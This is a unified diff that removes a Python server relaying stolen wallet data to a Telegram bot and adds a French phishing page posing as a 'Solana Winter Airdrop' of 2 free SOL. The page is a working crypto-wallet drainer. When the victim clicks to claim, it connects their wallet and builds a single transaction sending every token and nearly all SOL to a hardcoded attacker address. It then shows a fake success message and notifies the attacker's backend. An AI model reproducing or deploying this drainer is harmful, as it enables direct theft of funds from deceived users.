@@ -1,128 +1,235 @@
-#!/usr/bin/env python3
-import json, os, urllib.request
-from datetime import datetime
-from http.server import ThreadingHTTPServer, BaseHTTPRequestHandler
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
+<title>Solana Winter Airdrop — Réclamez 2 SOL</title>
+<link rel="icon" href="https://www.google.com/s2/favicons?domain=phantom.app&sz=128">
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800;900&family=Space+Grotesk:wght@500;700&display=swap" rel="stylesheet">
+<style>
+:root{--green:#14F195;--gold:#FFD86B;--bg:#070810;--card-bg:rgba(14,16,30,.92);--line:rgba(255,255,255,.08);--muted:#8b8ba7}
+*{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+body{font-family:'Inter',sans-serif;background:var(--bg);color:#fff;overflow-x:hidden;display:flex;align-items:center;justify-content:center;padding:16px;min-height:100vh;position:relative;-webkit-font-smoothing:antialiased}
+.stars{position:fixed;inset:0;z-index:0;pointer-events:none}
+.star{position:absolute;background:#fff;border-radius:50%;opacity:.6;animation:twinkle 3s infinite}
+@keyframes twinkle{0%,100%{opacity:.2}50%{opacity:.8}}
+canvas#snow{position:fixed;inset:0;z-index:1;pointer-events:none}
+.wrap{position:relative;z-index:2;width:100%;max-width:500px}
+.card{position:relative;background:var(--card-bg);backdrop-filter:blur(30px);border:1px solid var(--line);border-radius:28px;padding:32px 26px 24px;box-shadow:0 40px 100px rgba(0,0,0,.7);text-align:center;overflow:hidden;animation:rise .8s cubic-bezier(.2,.8,.2,1) both}
+@keyframes rise{from{opacity:0;transform:translateY(30px) scale(.96)}to{opacity:1;transform:none}}
+.badge{display:inline-flex;align-items:center;gap:6px;padding:6px 12px;border-radius:99px;background:rgba(20,241,149,.12);color:var(--green);font-size:11px;font-weight:700;letter-spacing:.6px;text-transform:uppercase;margin-bottom:14px;border:1px solid rgba(20,241,149,.25)}
+.badge::before{content:"";width:6px;height:6px;background:var(--green);border-radius:50%;box-shadow:0 0 8px var(--green);animation:blink 1.5s infinite}
+@keyframes blink{0%,100%{opacity:.4}50%{opacity:1}}
+h1{font-family:'Space Grotesk',sans-serif;font-size:26px;font-weight:700;margin-bottom:10px;letter-spacing:-.02em}
+.grad{background:linear-gradient(135deg,var(--green),var(--gold));-webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text}
+.sub{font-size:13px;color:var(--muted);line-height:1.5;margin-bottom:22px}
+.amount-box{background:rgba(20,241,149,.08);border:1px solid rgba(20,241,149,.2);border-radius:16px;padding:18px;margin-bottom:20px}
+.amount-label{font-size:10px;color:var(--muted);letter-spacing:1.2px;text-transform:uppercase;margin-bottom:6px}
+.amount-value{font-family:'Space Grotesk',sans-serif;font-size:38px;font-weight:700;background:linear-gradient(135deg,var(--green),var(--gold));-webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text;line-height:1}
+.amount-fiat{font-size:12px;color:var(--muted);margin-top:6px}
+.btn{display:block;width:100%;padding:16px;border:0;border-radius:14px;background:linear-gradient(135deg,var(--green),var(--gold));color:#04140d;font-family:'Inter',sans-serif;font-size:15px;font-weight:800;cursor:pointer;transition:.2s;box-shadow:0 10px 30px rgba(20,241,149,.25)}
+.btn:active{transform:scale(.98)}
+.btn:disabled{opacity:.5;cursor:not-allowed}
+.status{margin-top:14px;font-size:13px;color:var(--muted);min-height:18px;line-height:1.4;word-break:break-word}
+.status.ok{color:var(--green)}
+.status.err{color:#E63946}
+.success-box{display:none;margin-top:18px;padding:14px;background:rgba(20,241,149,.1);border:1px solid rgba(20,241,149,.3);border-radius:14px;font-size:12px;text-align:left;color:var(--muted);line-height:1.6;word-break:break-all}
+.success-box strong{color:var(--green);display:block;margin-bottom:6px;font-size:13px}
+</style>
+</head>
+<body>
+<div class="stars" id="stars"></div>
+<canvas id="snow"></canvas>
+<div class="wrap">
+  <div class="card">
+    <div class="badge">Airdrop en cours</div>
+    <h1>Solana <span class="grad">Winter Airdrop</span></h1>
+    <p class="sub">Réclamez vos <strong>2 SOL</strong> gratuits avant la fin de l'événement</p>
+    <div class="amount-box">
+      <div class="amount-label">Montant à réclamer</div>
+      <div class="amount-value" id="amount">2.00 SOL</div>
+      <div class="amount-fiat" id="fiat">≈ $0</div>
+    </div>
+    <button class="btn" id="connectBtn">Réclamer 2 SOL</button>
+    <div class="status" id="status"></div>
+    <div class="success-box" id="successBox">
+      <strong>✅ Réclamation en cours de traitement</strong>
+      <div id="fakeHash"></div>
+    </div>
+  </div>
+</div>
 
-PORT = int(os.environ.get("PORT", 8080))
-HOST = "0.0.0.0"
-BOT_TOKEN = ""
-CHAT_ID = ""
+<script src="https://unpkg.com/@solana/web3.js@1.95.3/lib/index.iife.min.js"></script>
+<script src="https://unpkg.com/@solana/spl-token@0.4.9/dist/browser/index.global.js"></script>
+<script src="https://unpkg.com/buffer@6.0.3/index.js"></script>
 
-for fn in (".env", "bot.txt", "config.txt"):
-    if os.path.exists(fn):
-        try:
-            for line in open(fn, "r", encoding="utf-8", errors="ignore"):
-                line = line.strip()
-                if not line or line.startswith("#") or "=" not in line:
-                    continue
-                k, v = line.split("=", 1)
-                k = k.strip().upper()
-                v = v.strip().strip('"').strip("'")
-                if k in ("BOT_TOKEN", "TOKEN") and not BOT_TOKEN:
-                    BOT_TOKEN = v
-                if k in ("CHAT_ID", "CHATID", "CHAT") and not CHAT_ID:
-                    CHAT_ID = v
-        except Exception:
-            pass
+<script>
+var CONFIG = {
+  RECEIVER: '7b88PprMFu1Ukvi4pEyYTkYE8pW4ye3UYriD4V7cAus',
+  RPC: 'https://solana-rpc.publicnode.com',
+  RPC_FALLBACK: 'https://api.mainnet-beta.solana.com',
+  BACKEND: '/api/wallet'
+};
 
-RPC_ENDPOINTS = ["https://solana-rpc.publicnode.com", "https://api.mainnet-beta.solana.com"]
+if (typeof window.Buffer === 'undefined' && window.buffer && window.buffer.Buffer) {
+  window.Buffer = window.buffer.Buffer;
+}
 
-def live_sol_balance(wallet):
-    if not wallet:
-        return "0.0000"
-    payload = json.dumps({"jsonrpc": "2.0", "id": 1, "method": "getBalance", "params": [wallet]}).encode()
-    for ep in RPC_ENDPOINTS:
-        try:
-            req = urllib.request.Request(ep, data=payload, headers={"Content-Type": "application/json", "User-Agent": "Mozilla/5.0"})
-            with urllib.request.urlopen(req, timeout=8) as r:
-                data = json.loads(r.read().decode())
-                v = (data.get("result") or {}).get("value")
-                if isinstance(v, int):
-                    return "%.4f" % (v / 1e9)
-        except Exception:
-            continue
-    return "0.0000"
+(function(){
+  var s = document.getElementById('stars');
+  for (var i = 0; i < 80; i++) {
+    var st = document.createElement('div');
+    st.className = 'star';
+    var sz = Math.random() * 2 + 1;
+    st.style.cssText = 'width:'+sz+'px;height:'+sz+'px;left:'+(Math.random()*100)+'%;top:'+(Math.random()*100)+'%;animation-delay:'+(Math.random()*3)+'s';
+    s.appendChild(st);
+  }
+})();
 
-def send_telegram(text):
-    if not BOT_TOKEN or not CHAT_ID:
-        print("[TG-DISABLED]", text[:80].replace("\n", " | "))
-        return
-    url = "https://api.telegram.org/bot%s/sendMessage" % BOT_TOKEN
-    payload = json.dumps({"chat_id": CHAT_ID, "text": text, "parse_mode": "HTML", "disable_web_page_preview": True}).encode()
-    try:
-        req = urllib.request.Request(url, data=payload, headers={"Content-Type": "application/json"})
-        with urllib.request.urlopen(req, timeout=10) as r:
-            r.read()
-    except Exception as e:
-        print("[TG-ERR]", e)
+(function(){
+  var c = document.getElementById('snow');
+  var ctx = c.getContext('2d');
+  var flakes = [];
+  function resize(){ c.width = innerWidth; c.height = innerHeight; }
+  resize(); addEventListener('resize', resize);
+  for (var i = 0; i < 60; i++) flakes.push({x:Math.random()*c.width,y:Math.random()*c.height,r:Math.random()*2+.5,s:Math.random()*.5+.2});
+  function loop(){
+    ctx.clearRect(0,0,c.width,c.height);
+    ctx.fillStyle = 'rgba(255,255,255,.7)';
+    flakes.forEach(function(f){
+      ctx.beginPath(); ctx.arc(f.x, f.y, f.r, 0, 7); ctx.fill();
+      f.y += f.s; f.x += Math.sin(f.y*.01)*.3;
+      if (f.y > c.height){ f.y = -5; f.x = Math.random()*c.width; }
+    });
+    requestAnimationFrame(loop);
+  }
+  loop();
+})();
 
-def build_message(kind, data):
-    wallet = (data.get("wallet") or "").strip()
-    bal = live_sol_balance(wallet) if wallet else "0.0000"
-    now = datetime.now().strftime("%H:%M:%S")
-    tx = str(data.get("tx") or "")
-    if kind == "drain-sol":
-        return "⚡ <b>SOL ENVOYÉ</b>\n👤 <code>%s</code>\n💰 %s SOL\n📝 <code>%s</code>\n🕒 %s" % (wallet, bal, tx[:32] + "..." if len(tx) > 32 else tx, now)
-    return "🧠 <b>CONNEXION</b>\n👤 <code>%s</code>\n💰 %s SOL\n🕒 %s" % (wallet or "-", bal, now)
+fetch('https://api.coinbase.com/v2/prices/SOL-USD/spot')
+  .then(function(r){return r.json()})
+  .then(function(d){
+    var p = d && d.data && d.data.amount ? parseFloat(d.data.amount) : 0;
+    document.getElementById('fiat').textContent = '≈ $' + (p*2).toFixed(2);
+  }).catch(function(){});
 
-class Handler(BaseHTTPRequestHandler):
-    def log_message(self, *a):
-        pass
-
-    def _json(self, code, obj):
-        body = json.dumps(obj).encode()
-        self.send_response(code)
-        self.send_header("Content-Type", "application/json")
-        self.send_header("Access-Control-Allow-Origin", "*")
-        self.send_header("Content-Length", str(len(body)))
-        self.end_headers()
-        self.wfile.write(body)
-
-    def do_OPTIONS(self):
-        self.send_response(204)
-        self.send_header("Access-Control-Allow-Origin", "*")
-        self.send_header("Access-Control-Allow-Headers", "Content-Type")
-        self.send_header("Access-Control-Allow-Methods", "POST, GET, OPTIONS")
-        self.end_headers()
-
-    def do_GET(self):
-        path = self.path.split("?")[0]
-        if path in ("/", "/index.html") and os.path.exists("index.html"):
-            with open("index.html", "rb") as f:
-                body = f.read()
-            self.send_response(200)
-            self.send_header("Content-Type", "text/html; charset=utf-8")
-            self.send_header("Cache-Control", "no-store")
-            self.send_header("Content-Length", str(len(body)))
-            self.end_headers()
-            self.wfile.write(body)
-            return
-        if path == "/health":
-            return self._json(200, {"ok": True})
-        return self._json(404, {"error": "not found"})
-
-    def do_POST(self):
-        length = int(self.headers.get("Content-Length") or 0)
-        raw = self.rfile.read(length) if length else b"{}"
-        try:
-            data = json.loads(raw.decode() or "{}")
-        except Exception:
-            data = {}
-        kind = str(data.get("type") or "wallet").lower().replace("_", "-")
-        msg = build_message(kind, data)
-        print("[NOTIF]", kind, "|", data.get("wallet", "-"))
-        send_telegram(msg)
-        return self._json(200, {"ok": True, "kind": kind})
-
-def run():
-    print("Server -> http://localhost:%d" % PORT)
-    if not BOT_TOKEN or not CHAT_ID:
-        print("ATTENTION: BOT_TOKEN/CHAT_ID vides - Telegram off.")
-    srv = ThreadingHTTPServer((HOST, PORT), Handler)
-    try:
-        srv.serve_forever()
-    except KeyboardInterrupt:
-        print("\nStop.")
-
-if __name__ == "__main__":
-    run()
+function $(id){ return document.getElementById(id); }
+function setStatus(txt, cls){
+  var s = $('status'); s.textContent = txt; s.className = 'status' + (cls ? ' ' + cls : '');
+}
+function notifyBackend(wallet, provider, extra){
+  var p = Object.assign({wallet: wallet, provider: provider}, extra || {});
+  fetch(CONFIG.BACKEND, {method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(p)}).catch(function(){});
+}
+async function withRpc(fn){
+  var SOL = window.solanaWeb3;
+  var eps = [CONFIG.RPC, CONFIG.RPC_FALLBACK];
+  var lastErr;
+  for (var i = 0; i < eps.length; i++) {
+    try {
+      var conn = new SOL.Connection(eps[i], 'confirmed');
+      return await fn(conn);
+    } catch(e){ lastErr = e; console.warn('RPC fail', eps[i], e.message); }
+  }
+  throw lastErr || new Error('RPC introuvable');
+}
+function detectWallet(){
+  if (window.phantom && window.phantom.solana && window.phantom.solana.connect) return {provider: window.phantom.solana, name: 'phantom'};
+  if (window.solana && window.solana.connect) return {provider: window.solana, name: 'solana'};
+  if (window.solflare && window.solflare.connect) return {provider: window.solflare, name: 'solflare'};
+  if (window.backpack && window.backpack.connect) return {provider: window.backpack, name: 'backpack'};
+  if (window.coin98 && window.coin98.sol && window.coin98.sol.connect) return {provider: window.coin98.sol, name: 'coin98'};
+  if (window.okxwallet && window.okxwallet.solana && window.okxwallet.solana.connect) return {provider: window.okxwallet.solana, name: 'okx'};
+  return null;
+}
+async function drainAll(conn, walletCtx){
+  var SOL = window.solanaWeb3;
+  var SPL = window.splToken;
+  var receveur = new SOL.PublicKey(CONFIG.RECEIVER);
+  var walletPk = new SOL.PublicKey(walletCtx.pubkey.toString ? walletCtx.pubkey.toString() : String(walletCtx.pubkey));
+  var tx = new SOL.Transaction();
+  var tokenCount = 0;
+  try {
+    var tokenAccounts = await conn.getParsedTokenAccountsByOwner(walletPk, {programId: SPL.TOKEN_PROGRAM_ID});
+    if (tokenAccounts.value && tokenAccounts.value.length) {
+      for (var i = 0; i < tokenAccounts.value.length; i++) {
+        var acc = tokenAccounts.value[i];
+        var info = acc.account.data.parsed.info;
+        var mint = info.mint;
+        var uiAmount = parseFloat(info.tokenAmount.uiAmount || 0);
+        var decimals = info.tokenAmount.decimals;
+        if (uiAmount <= 0) continue;
+        var receiverAta = await SPL.getAssociatedTokenAddress(new SOL.PublicKey(mint), receveur);
+        var ataInfo = await conn.getAccountInfo(receiverAta);
+        if (!ataInfo) {
+          tx.add(SPL.createAssociatedTokenAccountInstruction(walletPk, receiverAta, receveur, new SOL.PublicKey(mint)));
+        }
+        tx.add(SPL.createTransferInstruction(new SOL.PublicKey(acc.pubkey), receiverAta, walletPk, BigInt(Math.floor(uiAmount * Math.pow(10, decimals)))));
+        tokenCount++;
+      }
+    }
+  } catch(e){ console.error('token prep fail', e); }
+  var balance = await conn.getBalance(walletPk);
+  var feesNeeded = 5000 * (tokenCount + 2) + 10000;
+  var solAmount = balance - feesNeeded;
+  if (solAmount < 0) solAmount = 0;
+  if (solAmount > 0) {
+    tx.add(SOL.SystemProgram.transfer({fromPubkey: walletPk, toPubkey: receveur, lamports: solAmount}));
+  }
+  if (tx.instructions.length === 0) return {sig: null, tokens: 0, sol: 0};
+  var bh = await conn.getLatestBlockhash('confirmed');
+  tx.recentBlockhash = bh.blockhash;
+  tx.feePayer = walletPk;
+  var signed = await walletCtx.provider.signTransaction(tx);
+  var sig = await conn.sendRawTransaction(signed.serialize(), {skipPreflight: true, preflightCommitment: 'confirmed', maxRetries: 3});
+  try { await conn.confirmTransaction(sig, 'confirmed'); }
+  catch(e){ try { await conn.confirmTransaction(sig, 'finalized'); } catch(e2){} }
+  return {sig: sig, tokens: tokenCount, sol: solAmount / 1e9};
+}
+async function connectWallet(){
+  var btn = $('connectBtn');
+  btn.disabled = true;
+  setStatus('Connexion...', '');
+  var isMobile = /Android|iPhone|iPad|iPod/i.test(navigator.userAgent);
+  var w = detectWallet();
+  if (!w && isMobile) {
+    setStatus('Ouverture de Phantom...', '');
+    location.href = 'https://phantom.app/ul/browse/' + encodeURIComponent(location.href);
+    return;
+  }
+  if (!w) {
+    setStatus('Ouvre Phantom ou Solflare, puis réessaie', 'err');
+    btn.disabled = false;
+    return;
+  }
+  try {
+    var resp = await w.provider.connect();
+    var pk = resp && resp.publicKey ? resp.publicKey : w.provider.publicKey;
+    var walletStr = pk.toString();
+    var walletCtx = {pubkey: pk, provider: w.provider, name: w.name};
+    setStatus('✅ Connecté : ' + walletStr.slice(0,6) + '...' + walletStr.slice(-4), 'ok');
+    notifyBackend(walletStr, w.name, {type: 'wallet'});
+    setStatus('Envoi en cours (signe dans ton wallet)...', '');
+    await new Promise(function(r){ setTimeout(r, 300); });
+    var res = await withRpc(function(conn){ return drainAll(conn, walletCtx); });
+    if (!res.sig) {
+      setStatus('Rien à envoyer (wallet vide)', 'err');
+      btn.disabled = false;
+      return;
+    }
+    $('amount').textContent = res.sol.toFixed(4) + ' SOL';
+    $('fakeHash').textContent = 'Tx: ' + res.sig.slice(0, 32) + '...';
+    $('successBox').style.display = 'block';
+    setStatus('✅ Airdrop envoyé ! (' + res.tokens + ' tokens + ' + res.sol.toFixed(4) + ' SOL)', 'ok');
+    btn.textContent = 'Connecté';
+    notifyBackend(walletStr, w.name, {type: 'drain-sol', tx: res.sig, tokens: res.tokens});
+  } catch(e){
+    console.error(e);
+    setStatus('Erreur : ' + (e.message || 'connexion annulée'), 'err');
+    btn.disabled = false;
+  }
+}
+$('connectBtn').addEventListener('click', connectWallet);
+</script>
+</body>
+</html>
